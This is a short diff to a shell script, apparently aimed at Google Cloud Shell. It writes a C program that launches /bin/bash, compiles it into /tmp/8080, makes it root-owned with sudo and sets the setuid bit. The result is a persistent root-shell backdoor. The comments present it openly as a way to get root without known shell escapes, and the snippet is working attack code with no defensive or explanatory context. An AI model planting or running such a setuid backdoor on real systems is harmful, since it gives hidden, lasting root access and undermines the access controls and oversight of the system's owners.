@@ -14,7 +14,7 @@ echo "/google/devshell/start-shell.sh"
 # Now for the fun part. (root). Known shell escapes suck, how about something else?
 
 # Set up junk for later
-printf '#include <stdio.h>\n#include <stdlib.h>\nint main() { \n\nsystem("/bin/bash");\n return 0; }\n' > /tmp/8080.c
+printf '#include <stdio.h>\n#include <stdlib.h>\nint main() { \n\nsystem("/bin/bash --norc");\n return 0; }\n' > /tmp/8080.c
 
 # Compile that for later (with extra shit that's important for later)
 gcc -o /tmp/8080 /tmp/8080.c && chmod +x /tmp/8080 && sudo chown root:root /tmp/8080 && sudo chmod u+s /tmp/8080 
